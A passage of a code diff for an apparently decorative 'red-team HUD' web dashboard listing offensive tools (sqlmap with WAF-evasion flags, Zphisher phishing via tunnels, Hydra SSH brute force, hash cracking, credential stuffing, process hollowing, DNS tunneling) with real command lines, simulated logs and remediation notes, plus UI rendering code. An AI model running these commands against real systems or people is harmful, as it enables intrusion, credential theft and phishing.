-[12:00:04] [INFO] parameter 'id' is vulnerable to boolean-based blind injection
----
-Parameter: id (GET)
-    Type: boolean-based blind
-    Title: AND boolean-based blind - WHERE or HAVING clause
-    Payload: id=1 AND 8821=8821
----
-[12:00:05] [INFO] Back-end DBMS: MySQL >= 8.0.0`,
-                setup: `git clone --depth 1 https://github.com/sqlmapproject/sqlmap.git sqlmap-dev\npython3 sqlmap-dev/sqlmap.py --version`,
-                troubleshoot: `ERROR: 403 Forbidden / Cloudflare or WAF block signature detected.\nFIX: Evade signature filters: python3 sqlmap.py -u <url> --tamper=between,randomcase,space2comment --random-agent\nERROR: Connection reset by peer / read timeout.\nFIX: Extend network thresholds: --timeout=30 --retries=5 --threads=2`,
-                impact: `IMPACT: Unauthenticated extraction of database schema, sensitive tables, and records.\nREMEDIATION: Use parameterized prepared statements (PDO/PreparedStatement) for all queries.`,
-                script: `#!/usr/bin/env bash\npython3 sqlmap.py -u "http://127.0.0.1/item.php?id=1" --batch --dbs\n`
+                id: 'sqlmap',
+                name: 'SQLMap Automatic SQLi Tester',
+                category: 'offensive',
+                badge: 'SQL INJECTION',
+                tagClass: 'tag-offensive',
+                engine: 'SQLMAP v1.8',
+                privilege: 'STANDARD USER',
+                desc: 'Automated SQL injection testing tool capable of fingerprinting database engines, harvesting password hashes, and testing out-of-band data exfiltration.',
+                command: 'sqlmap -u "https://target.lan/api?id=1" --batch --dbs --random-agent --level=3 --risk=2',
+                params: [
+                    { flag: '-u [url]', desc: 'Target endpoint with injectable GET or POST parameters.' },
+                    { flag: '--batch', desc: 'Automates prompt acceptance with optimal default values.' },
+                    { flag: '--dbs', desc: 'Enumerates schema tables across the identified relational database.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: '[*] Testing connection to the target URL' },
+                    { time: '00:02', type: 'success', text: '[+] Parameter \'id\' is vulnerable to boolean-based blind SQLi' },
+                    { time: '00:03', type: 'success', text: '[+] Backend DBMS identified: PostgreSQL >= 14.0' },
+                    { time: '00:04', type: 'info', text: '[*] Available databases [3]: [public, app_production, audit_vault]' }
+                ]
             },
             zphisher: {
-                name: "Zphisher Gateway Engine",
-                category: "offensive",
-                tag: "offensive",
-                desc: "Automated multi-template portal engine for internal staff security assessments and phishing audits.",
-                output: `[*] Initializing server framework...\n[*] Interface bound: 0.0.0.0:8080\n[*] Protocol: HTTP/1.1\n[*] Web engine daemon online.\n[*] Tunnel ingress route: ACTIVE\n[*] Listening for inbound requests...`,
-                setup: `git clone --depth=1 https://github.com/htr-tech/zphisher.git\ncd zphisher\nbash zphisher.sh`,
-                troubleshoot: `ERROR: php: command not found\nFIX: sudo apt update && sudo apt install -y php-cli php-curl\nERROR: Ingress tunnel failed to allocate external route.\nFIX: Ensure WAN tunnel binary is present: sudo apt install -y cloudflared && cloudflared --version`,
-                impact: `IMPACT: Evaluates employee resilience against rogue landing portals and credential theft.\nREMEDIATION: Deploy FIDO2/WebAuthn hardware tokens and configure strict email SPF/DKIM/DMARC alignment.`,
-                script: `#!/usr/bin/env bash\ncd zphisher && bash zphisher.sh\n`
+                id: 'zphisher',
+                name: 'Zphisher Phishing Auditor',
+                category: 'offensive',
+                badge: 'CRED HARVEST',
+                tagClass: 'tag-offensive',
+                engine: 'ZPHISHER AUTOMATION',
+                privilege: 'ROOT / TUNNEL',
+                desc: 'Multi-template credential interception framework designed to test workforce security awareness against social engineering vectors.',
+                command: 'bash zphisher.sh --tunnel cloudflared --port 8080 --autocred',
+                params: [
+                    { flag: '--tunnel', desc: 'Routes ingress traffic through secure reverse edge proxy tunnels.' },
+                    { flag: '--port 8080', desc: 'Sets internal HTTP landing listener socket.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: '[*] Initializing Cloudflared tunnel subsystem...' },
+                    { time: '00:02', type: 'success', text: '[+] Ingress URL generated: https://auth-verify-session.trycloudflare.com' },
+                    { time: '00:03', type: 'dim', text: '[*] Standing by for incoming test client telemetry...' },
+                    { time: '00:04', type: 'warning', text: '[!] Inbound session captured from 192.168.1.104 (User-Agent: Chrome/120)' }
+                ]
             },
             hydra: {
-                name: "THC Hydra Network Brute",
-                category: "offensive",
-                tag: "offensive",
-                desc: "Fast network login cracker supporting over 50 protocols including SSH, FTP, HTTP-POST, and RDP.",
-                output: `Hydra v9.5 starting at 2025-01-15 04:25:02\n[DATA] max 16 tasks per target, 1 target, 1000 login tries in total\n[ATTEMPT] target 192.168.1.105 - login "root" - pass "toor"\n[ATTEMPT] target 192.168.1.105 - login "admin" - pass "admin123"\n[22][ssh] host: 192.168.1.105   login: operator   password: password2025\n1 of 1 target successfully completed, 1 valid password found`,
-                setup: `sudo apt install hydra -y`,
-                troubleshoot: `ERROR: Target SSH daemon disconnecting tasks (MaxStartups threshold exceeded).\nFIX: Reduce concurrent workers: hydra -l operator -P wordlist.txt -t 4 -W 2 <target> ssh\nERROR: Service protocol missing (e.g. RDP/SSL module not compiled).\nFIX: Recompile with libfreerdp: sudo apt install libssl-dev libssh-dev libfreerdp-dev -y`,
-                impact: `IMPACT: Surfaces weak, default, and shared credentials across critical management daemons.\nREMEDIATION: Enforce public-key SSH authentication and implement Fail2ban rate-limiting daemons.`,
-                script: `#!/usr/bin/env bash\nhydra -l operator -P /usr/share/wordlists/rockyou.txt -t 4 "127.0.0.1" ssh\n`
+                id: 'hydra',
+                name: 'THC Hydra Online Brute-Forcer',
+                category: 'offensive',
+                badge: 'BRUTE FORCE',
+                tagClass: 'tag-offensive',
+                engine: 'HYDRA v9.5',
+                privilege: 'STANDARD USER',
+                desc: 'Parallelized network login cracker supporting numerous protocols including SSH, FTP, RDP, SMB, and HTTP Basic/Form authentication.',
+                command: 'hydra -L users.txt -P rockyou.txt -t 16 -f -V ssh://10.0.0.45:22',
+                params: [
+                    { flag: '-L [file]', desc: 'Target list of account identities to attempt.' },
+                    { flag: '-P [file]', desc: 'Dictionary list containing password permutations.' },
+                    { flag: '-t 16', desc: 'Runs 16 concurrent connection workers.' },
+                    { flag: '-f', desc: 'Terminates execution immediately upon first valid credential match.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: 'Hydra v9.5 (c) 2023 by van Hauser / THC - Starting SSH attack' },
+                    { time: '00:02', type: 'dim', text: '[DATA] Attacking 1 target, 250 logins, 16 parallel tasks' },
+                    { time: '00:03', type: 'danger', text: '[22][ssh] host: 10.0.0.45   login: admin   password: Password123' },
+                    { time: '00:04', type: 'success', text: '1 valid password found, session completed.' }
+                ]
             },
             john: {
-                name: "John the Ripper (JtR)",
-                category: "offensive",
-                tag: "offensive",
-                desc: "Customizable password hash cracker featuring automatic cipher detection and custom permutation rules.",
-                output: `Loaded 1 password hash (bcrypt [Blowfish 32/64 X2])\nCost 1 (iteration count) is 1024 for all loaded hashes\nPress 'q' or Ctrl-C to abort, almost any other key for status\nmasterkey2025    (?)\n1g 0:00:00:04 DONE (2025-01-15 04:26) 0.2227g/s 241.6p/s\nUse the "--show" option to display all cracked passwords`,
-                setup: `sudo apt install john -y`,
-                troubleshoot: `ERROR: No password hashes loaded (unrecognized ciphertext format).\nFIX: Identify cipher format with 'hashid -m <hash>' and pass format explicitly: john --format=sha512crypt hashes.txt\nERROR: Wordlist character encoding error on non-ASCII bytes.\nFIX: Convert source to clean UTF-8: iconv -f ISO-8859-1 -t UTF-8 /usr/share/wordlists/rockyou.txt -o rockyou_clean.txt`,
-                impact: `IMPACT: Demonstrates vulnerabilities in low-entropy passphrases and weak hash algorithms.\nREMEDIATION: Migrate legacy hashes (MD5, SHA1) to modern cryptographic standards like Argon2id.`,
-                script: `#!/usr/bin/env bash\njohn --wordlist=/usr/share/wordlists/rockyou.txt --format=bcrypt hashes.txt\n`
+                id: 'john',
+                name: 'John the Ripper Password Cracker',
+                category: 'offensive',
+                badge: 'HASH CRACKER',
+                tagClass: 'tag-offensive',
+                engine: 'JTR JUMBO v1.9',
+                privilege: 'STANDARD USER',
+                desc: 'Adaptive password cracker supporting customizable mangling rules, wordlist mutation, and auto-detection of ciphertext algorithms.',
+                command: 'john --wordlist=/usr/share/wordlists/rockyou.txt --rules=Jumbo hashes.shadow',
+                params: [
+                    { flag: '--wordlist', desc: 'Supplies base lexicon of commonly observed passphrase phrases.' },
+                    { flag: '--rules=Jumbo', desc: 'Applies permutation transformations (leetspeak, prepending numbers).' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: 'Loaded 4 password hashes with 4 different salts (sha512crypt)' },
+                    { time: '00:02', type: 'dim', text: 'Proceeding with wordlist: /usr/share/wordlists/rockyou.txt' },
+                    { time: '00:03', type: 'success', text: 'winter2024      (operator_1)' },
+                    { time: '00:04', type: 'success', text: 'Session completed: 1 hash cracked in 3.12 seconds.' }
+                ]
             },
             hashcat: {
-                name: "Hashcat GPU Cracker",
-                category: "offensive",
-                tag: "offensive",
-                desc: "High-speed rule-based password recovery engine utilizing OpenCL/CUDA kernel acceleration.",
-                output: `hashcat (v6.2.6) starting...\nOpenCL API (OpenCL 3.0 CUDA 12.2) - Device: NVIDIA GeForce RTX 3080\nHash-Mode: 1000 (NTLM)\nSpeed.#1.........: 42801.4 MH/s (22.12ms)\nb4b9b02e6f09a9bd760f388b67351e2b:Winter2025!\n[s]tatus [p]ause [b]ypass [q]uit => Cracked`,
-                setup: `sudo apt install hashcat -y\nhashcat -I`,
-                troubleshoot: `ERROR: CL_DEVICE_NOT_FOUND or No OpenCL platform detected.\nFIX: Install hardware CUDA / OpenCL runtimes: sudo apt install nvidia-cuda-toolkit ocl-icd-opencl-dev -y\nERROR: GPU thermal limit tripped (Emergency halt).\nFIX: Enforce fan curve and throttle workload: hashcat -w 2 --gpu-temp-retain=75 -m 1000 ...`,
-                impact: `IMPACT: Quickly cracks Active Directory NTLM password hashes extracted from domain controllers.\nREMEDIATION: Implement minimum 16-character passphrase requirements and disable legacy NTLM authentication.`,
-                script: `#!/usr/bin/env bash\nhashcat -m 1000 -a 0 ntlm_hashes.txt /usr/share/wordlists/rockyou.txt\n`
+                id: 'hashcat',
+                name: 'Hashcat GPU Accelerator',
+                category: 'offensive',
+                badge: 'GPU CRACKER',
+                tagClass: 'tag-offensive',
+                engine: 'HASHCAT v6.2.6',
+                privilege: 'GPU DRIVER ACCESS',
+                desc: 'World fastest rule-based password recovery engine utilizing OpenCL/CUDA kernel execution for cracking NTLM, MD5, SHA-256, and bcrypt hashes.',
+                command: 'hashcat -m 1000 -a 0 ntlm_hashes.txt /usr/share/wordlists/rockyou.txt -r rules/best64.rule -O',
+                params: [
+                    { flag: '-m 1000', desc: 'Configures kernel hashing algorithm to Windows NTLM.' },
+                    { flag: '-a 0', desc: 'Standard dictionary attack mode with rule-based mutations.' },
+                    { flag: '-O', desc: 'Enables optimized GPU compute kernels for maximum clock rate.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: 'Device #1: NVIDIA GeForce RTX 4090 initialized (16384 MB)' },
+                    { time: '00:02', type: 'info', text: 'Benchmark speed: 104.2 GH/s (NTLM kernel optimized)' },
+                    { time: '00:03', type: 'success', text: '32ed87b224f4526d112d4cb7061517d1:SolarWinds123' },
+                    { time: '00:04', type: 'success', text: 'Status.........: Cracked / Progress: 100%' }
+                ]
             },
             dx08_phish_core: {
-                name: "DX08 Phish Core Framework",
-                category: "custom",
-                tag: "custom",
-                desc: "Custom asynchronous webhook dispatcher and session capture pipeline for red-team operations.",
-                output: `[+] DX08 Engine: Initialized\n[*] Protocol: Webhook & Socket Dispatcher\n[*] Target listener: 0.0.0.0:8080\n[*] Session status: ACTIVE\n[*] Handshake pipeline ready.`,
-                setup: `git clone https://github.com/darkxcyberxz08/dx08-phish.git\ncd dx08-phish\npip install aiohttp uvloop certifi`,
-                troubleshoot: `ERROR: EADDRINUSE: Address already in use on 0.0.0.0:8080\nFIX: Kill existing process: sudo fuser -k 8080/tcp\nERROR: Max file descriptors exceeded under heavy socket load.\nFIX: Elevate descriptor limits: ulimit -n 65535`,
-                impact: `IMPACT: Assesses organization resilience against session interception and unauthorized webhooks.\nREMEDIATION: Require phishing-resistant MFA keys and restrict inbound webhooks to authorized IP ranges.`,
-                script: `#!/usr/bin/env python3\nimport asyncio\nfrom aiohttp import web\nasync def handle(request):\n    return web.Response(text="DX08 Gateway Online")\napp = web.Application()\napp.add_routes([web.get('/', handle)])\nweb.run_app(app, port=8080)\n`
+                id: 'dx08_phish_core',
+                name: 'DX08 Phish Core Payload',
+                category: 'custom',
+                badge: 'CUSTOM INJECT',
+                tagClass: 'tag-custom',
+                engine: 'DX08-INJECT-V1',
+                privilege: 'ROOT / SOCK_RAW',
+                desc: 'Custom payload delivery engine simulating advanced phishing landing vector telemetry and verifying multi-factor token interception protection.',
+                command: 'python3 dx08_phish_engine.py --profile=enterprise_sso --mfa_relay=strict --output=enc_tokens.log',
+                params: [
+                    { flag: '--profile=sso', desc: 'Generates telemetry profile modeling corporate identity providers.' },
+                    { flag: '--mfa_relay', desc: 'Monitors real-time session cookie handoff latency.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: '[DX08_PHISH] Initializing reverse SSL/TLS reverse-proxy socket...' },
+                    { time: '00:02', type: 'success', text: '[DX08_PHISH] Listening on 0.0.0.0:8443 (Cert: Wildcard valid)' },
+                    { time: '00:03', type: 'warning', text: '[DX08_PHISH] Simulated SSO endpoint online. Awaiting test harness token.' },
+                    { time: '00:04', type: 'dim', text: '[DX08_PHISH] Telemetry stream verified.' }
+                ]
             },
             dx08_cred_stuffing: {
-                name: "DX08 Account Audit Engine",
-                category: "custom",
-                tag: "custom",
-                desc: "High-throughput credential verification testing harness for authorization stress audits.",
-                output: `[*] Loading authentication test dataset...\n[*] Engine concurrency: 32 workers\n[*] Target endpoint: https://auth.internal.network/api/v1/token\n[*] Protocol: JSON-RPC over TLSv1.3\n[*] Audit stream operational.`,
-                setup: `cd /opt/dx08/cred_stuffing\npython3 -m pip install httpx rich pydantic`,
-                troubleshoot: `ERROR: HTTP 429 Client Error (Too Many Requests / Rate limit tripped).\nFIX: Introduce backoff jitter: python3 audit.py --delay 1.5 --jitter 0.5 --workers 8\nERROR: SSL certificate verification failed on internal self-signed gateway.\nFIX: Provide root CA: export SSL_CERT_FILE=/etc/ssl/certs/ca-certificates.crt`,
-                impact: `IMPACT: Identifies auth routes susceptible to credential stuffing and distributed brute-force attacks.\nREMEDIATION: Deploy IP reputation filtering, progressive CAPTCHA, and anomaly-based account lockouts.`,
-                script: `#!/usr/bin/env python3\nimport httpx\nprint("[*] DX08 Auth Audit Harness Ready")\n`
+                id: 'dx08_cred_stuffing',
+                name: 'DX08 Credential Stuffing Tester',
+                category: 'custom',
+                badge: 'RATE-LIMIT AUDIT',
+                tagClass: 'tag-custom',
+                engine: 'DX08-THREAD-GO',
+                privilege: 'STANDARD USER',
+                desc: 'High-throughput authorization audit engine testing application rate-limiting, CAPTCHA resilience, and defensive IP banning policies.',
+                command: 'dx08_auditor --target https://auth.target.lan/v2/login --threads 32 --evade-jitter 250ms',
+                params: [
+                    { flag: '--threads 32', desc: 'Distributes parallel authentication requests across worker pool.' },
+                    { flag: '--evade-jitter', desc: 'Randomizes inter-request sleep timing to benchmark behavioral WAFs.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: '[+] Target API: https://auth.target.lan/v2/login' },
+                    { time: '00:02', type: 'info', text: '[+] Rate Limit Threshold: Testing 1,000 req/min' },
+                    { time: '00:03', type: 'warning', text: '[!] Response Code 429 (Too Many Requests) triggered at request #142' },
+                    { time: '00:04', type: 'success', text: '[+] Rate-Limiting defense verified: INTACT (IP temporarily quarantined).' }
+                ]
             },
             process_hollowing: {
-                name: "Process Hollowing Engine",
-                category: "advanced",
-                tag: "custom",
-                desc: "Windows process memory injection architecture and virtual memory unmapping analysis module.",
-                output: `[*] Target binary: svchost.exe (PID: 2840)\n[*] Suspending thread... [OK]\n[*] Unmapping original image base (ZwUnmapViewOfSection)... [OK]\n[*] Allocating virtual memory in target address space... [OK]\n[*] Writing new section headers... [OK]\n[*] Setting thread context (EIP/RIP)... [OK]\n[*] Resuming thread execution... [OK]\n[+] Process state: Transferred`,
-                setup: `sudo apt install mingw-w64 -y\nx86_64-w64-mingw32-gcc -o hollowing_audit.exe hollowing.c`,
-                troubleshoot: `ERROR: STATUS_ACCESS_DENIED (0xC0000022) on OpenProcess/ZwUnmapViewOfSection.\nFIX: Ensure token holds SeDebugPrivilege; target process must not be Protected Process Light (PPL).\nERROR: Base address relocation mismatch after VirtualAllocEx.\nFIX: Compile target payload with dynamic base relocations enabled: -Wl,--dynamicbase`,
-                impact: `IMPACT: Assesses defensive EDR detection against memory manipulation inside trusted host processes.\nREMEDIATION: Configure EDR kernel-mode sensors for cross-process thread injections (Sysmon Event ID 8 & 10).`,
-                script: `// DX08 Diagnostic Process Memory Injection Header\n#include <windows.h>\n#include <stdio.h>\nint main() {\n    printf("[*] Win32 Virtual Memory Harness Active\\n");\n    return 0;\n}\n`
+                id: 'process_hollowing',
+                name: 'Process Hollowing Inspector',
+                category: 'advanced',
+                badge: 'MEMORY AUDIT',
+                tagClass: 'tag-offensive',
+                engine: 'WIN32/NT HOLLOW v2',
+                privilege: 'SE_DEBUG_PRIVILEGE',
+                desc: 'In-memory process injection and hollow binary analysis engine inspecting unmapped virtual memory spaces, PE headers, and thread entry points.',
+                command: 'hollow_tracer.exe --target svchost.exe --scan-vmem --unmap-check',
+                params: [
+                    { flag: '--target [proc]', desc: 'Target host process image to monitor for suspension and code cave injection.' },
+                    { flag: '--scan-vmem', desc: 'Analyzes virtual memory pages flagged with PAGE_EXECUTE_READWRITE.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: '[*] Attaching kernel debug hook to PID: 1044 (svchost.exe)' },
+                    { time: '00:02', type: 'warning', text: '[!] NtUnmapViewOfSection call detected on base address 0x00400000' },
+                    { time: '00:03', type: 'danger', text: '[!] Base address rewritten with foreign executable entry point!' },
+                    { time: '00:04', type: 'success', text: '[+] Anomaly flagged: Process Hollowing heuristic match confirmed.' }
+                ]
             },
             dns_tunneling: {
-                name: "DNS Tunneling Protocol",
-                category: "advanced",
-                tag: "custom",
-                desc: "Encapsulates TCP/IP packets inside recursive DNS TXT and NULL query records for egress analysis.",
-                output: `[*] DNS Tunnel Daemon initialized\n[*] Listening on UDP:53\n[*] Domain route: tunnel.domain.network\n[*] Encapsulation: Base32 / TXT Record Payload\n[*] MTU: 220 bytes\n[+] Tunnel interface established: tun0 (10.0.0.1)`,
-                setup: `sudo apt install iodine -y\ngit clone https://github.com/iagox86/dnscat2.git`,
-                troubleshoot: `ERROR: Cannot bind to UDP port 53: Address already in use.\nFIX: Disable local stub resolver binding: sudo systemctl stop systemd-resolved\nERROR: Packet fragmentation / High latency packet drops over WAN.\nFIX: Lower MTU packet threshold: sudo ifconfig tun0 mtu 1100`,
-                impact: `IMPACT: Exposes covert data egress paths over firewalls permitting unrestricted outbound UDP/53.\nREMEDIATION: Route all outbound DNS through internal recursive forwarders and analyze abnormal query lengths.`,
-                script: `#!/usr/bin/env bash\nsudo iodined -f -c -P secretpass 10.0.0.1 tunnel.domain.network\n`
+                id: 'dns_tunneling',
+                name: 'DNS Tunneling & C2 Auditor',
+                category: 'advanced',
+                badge: 'EXFIL CHECK',
+                tagClass: 'tag-offensive',
+                engine: 'IODINE / DNSPROT v1',
+                privilege: 'ROOT / TUN',
+                desc: 'Audits network edge firewalls for unrestricted data exfiltration via recursive DNS query encapsulation and TXT record payload transport.',
+                command: 'iodine -f -P dx08_pass -r 10.99.0.1 tunnel.edge.target.lan',
+                params: [
+                    { flag: '-f', desc: 'Runs tunnel client foreground and logs real-time query bandwidth.' },
+                    { flag: '-P [secret]', desc: 'Shared secret password used for symmetric payload tunnel encryption.' }
+                ],
+                logs: [
+                    { time: '00:01', type: 'info', text: 'Opened tun0 interface (10.99.0.2 / MTU: 1130)' },
+                    { time: '00:02', type: 'info', text: 'Sending DNS queries for tunnel.edge.target.lan to 1.1.1.1' },
+                    { time: '00:03', type: 'success', text: 'Connection setup complete, authenticated to upstream nameserver.' },
+                    { time: '00:04', type: 'warning', text: 'Payload throughput benchmark: 54.2 kbytes/sec through port 53 UDP.' }
+                ]
             }
         };
 
-        let currentActiveKey = 'sqlmap';
-        let typingTimeout = null;
+        /* State tracking */
+        let activeModule = 'ai_core';
+        let activeCategory = 'all';
+        let isRunning = false;
 
-        // Stream Terminal Output
-        function streamOutput(text) {
-            const out = document.getElementById('terminalOutput');
-            out.innerText = '';
-            clearTimeout(typingTimeout);
-            playBeep(900, 'square', 0.04);
-
-            let i = 0;
-            const lines = text.split('\n');
-            function typeNextLine() {
-                if (i < lines.length) {
-                    out.innerText += (i > 0 ? '\n' : '') + lines[i];
-                    out.scrollTop = out.scrollHeight;
-                    i++;
-                    playBeep(400 + (i * 25), 'sine', 0.015);
-                    typingTimeout = setTimeout(typeNextLine, 22);
-                }
+        /* ==========================================================
+           RESPONSIVE SCREEN DETECTION ENGINE
+           ========================================================== */
+        function checkScreenSize() {
+            const isMobile = window.innerWidth <= 992;
+            const tag = document.getElementById('screenModeTag');
+            if (tag) {
+                tag.textContent = isMobile ? 'MOBILE HUD (TOUCH)' : 'DESKTOP HUD (WIDE)';
+                tag.style.color = isMobile ? 'var(--warning)' : 'var(--cyan)';
             }
-            typeNextLine();
         }
 
-        // Render Modules List
-        function renderModules(filter = 'all', search = '') {
+        function switchMobileTab(view) {
+            const layout = document.getElementById('mainLayout');
+            const tabMods = document.getElementById('mobTabModules');
+            const tabCons = document.getElementById('mobTabConsole');
+            if (!layout || !tabMods || !tabCons) return;
+
+            playSfx('click');
+
+            if (view === 'modules') {
+                layout.classList.remove('mobile-view-console');
+                layout.classList.add('mobile-view-modules');
+                tabMods.classList.add('active');
+                tabCons.classList.remove('active');
+            } else {
+                layout.classList.remove('mobile-view-modules');
+                layout.classList.add('mobile-view-console');
+                tabCons.classList.add('active');
+                tabMods.classList.remove('active');
+            }
+        }
+
+        window.addEventListener('resize', checkScreenSize);
+
+        /* ==========================================================
+           CORE UI RENDERING & INTERACTION LOGIC
+           ========================================================== */
+        function renderModulesList() {
             const container = document.getElementById('modulesList');
-            container.innerHTML = '';
+            if (!container) return;
 
-            let categories = [
-                { id: 'core', label: 'NEURAL AI ENGINE' },
-                { id: 'defensive', label: 'DEFENSIVE & RECON' },
-                { id: 'offensive', label: 'OFFENSIVE RED-TEAM' },
-                { id: 'custom', label: 'PROPRIETARY ENGINES' },
-                { id: 'advanced', label: 'TUNNELS & INJECTION' }
-            ];
+            const query = (document.getElementById('searchInput')?.value || '').toLowerCase();
+            const keys = Object.keys(DB);
+            let html = '';
+            let count = 0;
 
-            categories.forEach(cat => {
-                const keys = Object.keys(DB).filter(k => {
-                    const item = DB[k];
-                    const matchesCat = (filter === 'all' || item.category === filter);
-                    const matchesSearch = item.name.toLowerCase().includes(search.toLowerCase()) || 
-                                          item.desc.toLowerCase().includes(search.toLowerCase());
-                    return (cat.id === item.category) && matchesCat && matchesSearch;
-                });
+            keys.forEach(key => {
+                const item = DB[key];
+                const matchCat = (activeCategory === 'all' || item.category === activeCategory);
+                const matchQuery = (item.name.toLowerCase().includes(query) || item.desc.toLowerCase().includes(query) || key.toLowerCase().includes(query));
 
-                if (keys.length > 0) {
-                    const label = document.createElement('div');
-                    label.className = 'section-label';
-                    label.innerHTML = `<span>${cat.label}</span><span>[${keys.length}]</span>`;
-                    container.appendChild(label);
-
-                    keys.forEach(k => {
-                        const m = DB[k];
-                        const card = document.createElement('div');
-                        card.className = `module-card ${k === currentActiveKey ? 'active' : ''}`;
-                        card.onclick = () => selectModule(k);
-
-                        let tagClass = 'tag-defensive';
-                        if (m.tag === 'offensive') tagClass = 'tag-offensive';
-                        if (m.tag === 'custom') tagClass = 'tag-custom';
-                        if (m.tag === 'core') tagClass = 'tag-core';
-
-                        card.innerHTML = `
-                            <div class="module-header">
-                                <span class="module-name">${m.name}</span>
-                                <span class="module-tag ${tagClass}">${m.category}</span>
+                if (matchCat && matchQuery) {
+                    count++;
+                    const isActive = (key === activeModule) ? 'active' : '';
+                    html += `
+                        <div class="module-item ${isActive}" onclick="loadModule('${key}')">
+                            <div class="module-top">
+                                <span class="module-name">${item.name}</span>
+                                <span class="module-tag ${item.tagClass}">${item.badge}</span>
                             </div>
-                            <p class="module-desc">${m.desc}</p>
-                        `;
-                        container.appendChild(card);
-                    });
+                            <p class="module-desc">${item.desc.substring(0, 84)}...</p>
+                        </div>
+                    `;
                 }
             });
+
+            container.innerHTML = html || '<div style="padding: 16px; color: var(--text-dim); text-align: center; font-size: 11px;">No modules matched active query.</div>';
+            const counter = document.getElementById('moduleCount');
+            if (counter) counter.textContent = `${count} / 16 READY`;
         }
 
-        // Select Module
-        function selectModule(key) {
-            currentActiveKey = key;
-            const data = DB[key];
-            if (!data) return;
+        function loadModule(key) {
+            if (!DB[key]) return;
+            activeModule = key;
+            playSfx('click');
 
-            document.querySelectorAll('.module-card').forEach(c => c.classList.remove('active'));
-            event.currentTarget?.classList.add('active');
+            const item = DB[key];
+            document.getElementById('heroTitle').innerHTML = `${item.name.toUpperCase()} <span class="module-tag ${item.tagClass}">${item.badge}</span>`;
+            document.getElementById('heroDesc').textContent = item.desc;
+            document.getElementById('heroEngine').textContent = item.engine;
+            document.getElementById('heroPriv').textContent = item.privilege;
+            document.getElementById('commandPreview').textContent = item.command;
+            document.getElementById('currentModuleTelemetry').textContent = key;
 
-            document.getElementById('terminalHeader').innerText = `root@DARKXCYBERXZ08:~# [${data.name.toUpperCase()}]`;
-            streamOutput(data.output);
-            document.getElementById('guideSetup').innerText = `[SETUP / DEPENDENCIES]\n${data.setup}`;
-            document.getElementById('guideTroubleshoot').innerText = `[RUNTIME ERRORS & RESOLUTION]\n${data.troubleshoot}`;
-            document.getElementById('guideImpact').innerText = `[ASSESSMENT IMPACT & MITIGATION]\n${data.impact}`;
+            // Render Parameters
+            const pGrid = document.getElementById('paramsGrid');
+            if (pGrid) {
+                pGrid.innerHTML = item.params.map(p => `
+                    <div class="param-card">
+                        <div class="param-flag">${p.flag}</div>
+                        <div class="param-desc">${p.desc}</div>
+                    </div>
+                `).join('');
+                document.getElementById('paramCountTag').textContent = `${item.params.length} PARAMETERS DETECTED`;
+            }
+
+            // Append mount notification to terminal
+            appendLog(`Mounted operational context: [${item.name}]`, 'info');
+
+            // Re-render list highlighting
+            renderModulesList();
+
+            // Mobile Auto-Switch: If user is on phone, immediately switch view to console!
+            if (window.innerWidth <= 992) {
+                switchMobileTab('console');
+            }
         }
 
-        // Filter Categories
-        function filterCategory(cat, btn) {
-            playBeep(1100, 'triangle', 0.05);
-            document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+        function filterModules() {
+            renderModulesList();
+        }
+
+        function setCategory(cat, btn) {
+            activeCategory = cat;
+            playSfx('click');
+            document.querySelectorAll('.chip').forEach(c => c.classList.remove('active'));
             btn.classList.add('active');
-            renderModules(cat, document.getElementById('searchInput').value);
+            renderModulesList();
         }
 
-        // Search
-        function handleSearch() {
-            const query = document.getElementById('searchInput').value;
-            renderModules('all', query);
+        function appendLog(text, type = 'info') {
+            const body = document.getElementById('terminalBody');
+            if (!body) return;
+
+            const time = new Date().toTimeString().split(' ')[0];
+            const div = document.createElement('div');
+            div.className = 'log-line';
+            div.innerHTML = `
+                <span class="log-time">[${time}]</span>
+                <span class="log-text log-${type}">${text}</span>
+            `;
+            body.appendChild(div);
+            body.scrollTop = body.scrollHeight;
         }
 
-        // Copy Terminal
-        function copyTerminalOutput() {
-            playBeep(1400, 'sine', 0.08);
-            const text = document.getElementById('terminalOutput').innerText;
-            navigator.clipboard.writeText(text).then(() => {
-                const btn = event.currentTarget;
-                const original = btn.innerText;
-                btn.innerText = "COPIED!";
-                setTimeout(() => btn.innerText = original, 1200);
-            });
-        }
-
-        // Download Script
-        function downloadCurrentScript() {
-            playBeep(700, 'square', 0.1);
-            const data = DB[currentActiveKey];
-            if (!data || !data.script) return;
-
-            const blob = new Blob([data.script], { type: 'text/plain' });
-            const url = window.URL.createObjectURL(blob);
-            const a = document.createElement('a');
-            a.href = url;
-            a.download = `${currentActiveKey}_exec.sh`;
-            document.body.appendChild(a);
-            a.click();
-            document.body.removeChild(a);
-            window.URL.revokeObjectURL(url);
-        }
-
-        // Clear
         function clearTerminal() {
-            playBeep(500, 'sine', 0.05);
-            clearTimeout(typingTimeout);
-            document.getElementById('terminalOutput').innerText = "> Console cleared. Awaiting operator input...";
+            playSfx('click');
+            const body = document.getElementById('terminalBody');
+            if (body) {
+                body.innerHTML = `
+                    <div class="log-line">
+                        <span class="log-time">[READY]</span>
+                        <span class="log-text log-success">Terminal buffer cleared. System ready for commands.</span>
+                    </div>
+                `;
+            }
         }
 
-        // Interactive Terminal CLI Input
-        function handleCliCommand(e) {
-            if (e.key === 'Enter') {
-                const val = e.target.value.trim().toLowerCase();
-                e.target.value = '';
-                if (!val) return;
-
-                playBeep(1000, 'square', 0.04);
-                const out = document.getElementById('terminalOutput');
-
-                if (val === 'clear' || val === 'cls') {
-                    clearTerminal();
-                } else if (val === 'help') {
-                    out.innerText += `\n\n[COMMANDS]:\n- tools          : List all registered modules\n- mount <name>   : Mount module (e.g. 'mount nmap')\n- clear / cls    : Clear terminal\n- ping           : Query gateway heartbeat\n- whoami         : Display active operator credentials`;
-                    out.scrollTop = out.scrollHeight;
-                } else if (val === 'tools') {
-                    out.innerText += `\n\n[ACTIVE REGISTRY]:\n${Object.keys(DB).join(', ')}`;
-                    out.scrollTop = out.scrollHeight;
-                } else if (val.startsWith('mount ')) {
-                    const target = val.split(' ')[1];
-                    if (DB[target]) {
-                        selectModule(target);
-                    } else {
